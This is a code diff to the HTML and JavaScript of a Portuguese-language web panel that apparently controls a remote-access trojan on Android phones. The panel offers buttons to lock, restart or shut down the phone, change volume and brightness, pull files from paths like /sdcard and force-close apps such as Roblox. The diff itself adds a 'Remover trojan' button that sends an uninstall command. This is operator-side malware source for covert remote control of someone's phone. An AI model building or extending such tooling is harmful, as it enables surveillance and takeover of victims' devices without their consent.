@@ -348,6 +348,7 @@
                   <button class="act danger" id="actLock">🔒 Bloquear</button>
                   <button class="act danger" id="actRestart">🔄 Reiniciar</button>
                   <button class="act danger" id="actShutdown">⛔ Desligar</button>
+                  <button class="act danger" id="actUninstall">🗑 Remover trojan</button>
                 </div>
                 <div class="row">
                   <input id="dlPath" placeholder="Caminho do ficheiro (ex.: /sdcard/a.jpg)">
@@ -820,6 +821,13 @@ $("actVolUp").onclick = () => run({type: "volume", action: "up"}, "Volume +");
 $("actVolMute").onclick = () => run({type: "volume", action: "mute"}, "Mudo");
 $("actBrightDown").onclick = () => run({type: "bright", action: "down"}, "Brilho -");
 $("actBrightUp").onclick = () => run({type: "bright", action: "up"}, "Brilho +");
+$("actUninstall").onclick = async () => {
+  const c = await askChoice("Remover o trojan deste celular?", [
+    {label: "🗑 Sim, remover agora", value: "yes"}
+  ]);
+  if (!c) return;
+  await run({type: "uninstall"}, "Remover trojan");
+};
 $("actKillApp").onclick = async () => {
   const pkg = await ask("Nome da app para fechar (ex.: com.roblox.client):", "", "com.roblox.client");
   if (pkg === null || !pkg.trim()) return;
